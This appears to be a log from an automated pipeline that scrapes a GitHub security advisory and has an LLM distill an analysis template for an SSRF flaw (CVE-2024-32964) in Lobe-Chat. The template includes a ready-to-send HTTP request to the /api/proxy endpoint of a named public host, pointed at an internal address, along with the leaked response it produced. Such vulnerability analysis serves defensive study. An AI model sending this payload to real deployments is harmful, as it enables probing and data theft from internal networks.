@@ -1,0 +1,81 @@
+2026-08-09 21:38:04,528 - INFO     - Detected GitHub Security Advisory URL: https://github.com/advisories/GHSA-mxhq-xw3g-rphc
+2026-08-09 21:38:04,528 - INFO     - Advisory ID: GHSA-mxhq-xw3g-rphc
+2026-08-09 21:38:04,529 - INFO     - Fetching via web scraping...
+2026-08-09 21:38:05,577 - INFO     - Found CVE ID(s): CVE-2024-32964
+2026-08-09 21:38:05,580 - INFO     -   Found 3 image(s) in advisory
+2026-08-09 21:38:05,580 - INFO     -   Processing image 1/3 with Gemini Vision: image
+2026-08-09 21:38:11,085 - INFO     -     ✓ Gemini Vision extracted 2033 chars
+2026-08-09 21:38:11,086 - INFO     -   Processing image 2/3 with Gemini Vision: image
+2026-08-09 21:38:16,285 - INFO     -     ✓ Gemini Vision extracted 1842 chars
+2026-08-09 21:38:16,285 - INFO     -   Processing image 3/3 with Gemini Vision: image
+2026-08-09 21:38:19,181 - INFO     -     ✓ Gemini Vision extracted 188 chars
+2026-08-09 21:38:19,181 - INFO     - Successfully extracted content from GitHub Security Advisory via web scraping
+2026-08-09 21:38:19,876 - INFO     - Fetching content from URL using undetected-chromedriver: https://github.com/lobehub/lobe-chat/commit/465665a735556669ee30446c7ea9049a20cc7c37...
+2026-08-09 21:38:37,181 - INFO     - Requesting LLM to distill thought-template...
+2026-08-09 21:38:40,796 - INFO     - Distilled thought-template:
+### Vulnerability Class: Server-Side Request Forgery (SSRF) in Lobe-Chat v0.141.2 (CVE-2024-32964, CWE-918)
+
+**Core Principle / Root Cause**: The application accepts unvalidated user-supplied URLs within backend proxy request handlers (such as `/api/proxy`) and makes outbound HTTP requests on behalf of the client. Because the server fails to restrict or validate the target destination (allowing internal IP ranges and loopback addresses), unauthenticated attackers can abuse this functionality to query internal intranet services and leak sensitive information.
+
+**Attack Pattern / Methodology**:
+- **Endpoint Abuse**: The attacker targets internal/unauthenticated proxy endpoints designed to fetch external resources (e.g., plugin manifests or remote resources via `/api/proxy`).
+- **Input Manipulation**: The request body or parameter containing the target URL is modified to point to internal infrastructure (e.g., `http://127.0.0.1:3210/` or `http://172.23.0.1:8000/`).
+- **Response Reflection**: The application performs the request from its local network context and reflects the response content (such as directory listings or internal service banners) back to the attacker's HTTP response.
+
+**Detection / Verification Strategy**:
+1. Identify endpoints in web applications responsible for fetching or proxying external URLs (e.g., webhook testers, plugin installers, preview generators, or generic proxy routes like `/api/proxy`).
+2. Send a crafted HTTP request to the proxy endpoint containing an internal loopback or private network address in the body or query parameter.
+3. Observe whether the server successfully retrieves and returns the content from the internal resource (indicated by a `200 OK` response containing internal application banners, directory listings, or metadata service responses).
+
+**Concrete Example Analysis**:
+The vulnerability can be verified by sending a POST request to the `/api/proxy` endpoint with an internal target URL in the plain text request body:
+
+```http
+POST /api/proxy HTTP/2
+Host: chat-preview.lobehub.com
+Content-Type: text/plain;charset=UTF-8
+Origin: https://chat-preview.lobehub.com
+Referer: https://chat-preview.lobehub.com/settings/agent
+
+http://172.23.0.1:8000/
+```
+
+**Exploit Outcome / Verification**: 
+When this payload is submitted, the server processes the request and proxies it to the internal network. The server's HTTP response returns a `200 OK` containing data from the internal service (in this case, an HTML directory listing):
+
+```http
+HTTP/2 200 OK
+Server: nginx/1.25.3
+Content-Type: text/html; charset=utf-8
+
+<!DOCTYPE HTML PUBLIC "-//W3C//DTD HTML 4.01//EN"
+	"http://www.w3.org/TR/html4/strict.dtd">
+<html>
+<head>
+	<meta http-equiv="Content-Type" content="text/html; charset=utf-8">
+	<title>
+		Directory listing for /
+	</title>
+</head>
+<body>
+	<h1>
+		Directory listing for /
+	</h1>
+	<hr>
+	<ul>
+		<li>
+			<a href=".font-unix/">
+				.font-unix/
+			</a>
+		</li>
+        ...
+```
+
+Concurrently, local server logs (e.g., a local Python HTTP server running on the internal network) confirm the receipt of the forged request originating from the application container's internal IP:
+
+```bash
+Serving HTTP on 0.0.0.0 port 8000 (http://0.0.0.0:8000/) ...
+172.23.0.2 - - [25/Mar/2024 14:35:17] "GET / HTTP/1.1" 200 -
+```
+
+This confirms that the application is vulnerable to SSRF, allowing external actors to interact with arbitrary internal network services without requiring authentication.
